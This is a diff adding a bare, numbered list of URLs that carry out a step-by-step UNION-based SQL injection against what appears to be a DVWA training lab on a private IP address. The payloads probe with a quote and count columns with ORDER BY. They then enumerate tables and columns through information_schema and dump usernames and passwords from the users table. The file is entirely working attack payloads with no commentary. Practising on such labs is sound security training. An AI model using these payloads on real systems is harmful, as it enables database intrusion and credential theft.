@@ -1,0 +1,13 @@
+1. http://10.201.162.231/vulnerabilities/sqli/?id=1&Submit=Submit#
+2. http://10.201.162.231/vulnerabilities/sqli/?id=1'&Submit=Submit#
+3. http://10.201.162.231/vulnerabilities/sqli/?id=1' order by 1--+&Submit=Submit#
+4. http://10.201.162.231/vulnerabilities/sqli/?id=1' order by 10--+&Submit=Submit#
+5. http://10.201.162.231/vulnerabilities/sqli/?id=1' order by 5--+&Submit=Submit#
+6. http://10.201.162.231/vulnerabilities/sqli/?id=1' order by 2--+&Submit=Submit#
+ 
+7. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,2 --+&Submit=Submit#
+8. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,table_name from information_schema.tables --+&Submit=Submit#
+9. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,column_name from information_schema.columns where table_name='users' --+&Submit=Submit#
+10. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,user from users --+&Submit=Submit#
+11. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,password from users --+&Submit=Submit#
+12. http://10.201.162.231/vulnerabilities/sqli/?id=1' union select 1,group_concat("Username: ", user, ", Password: ", password) from users --+&Submit=Submit#
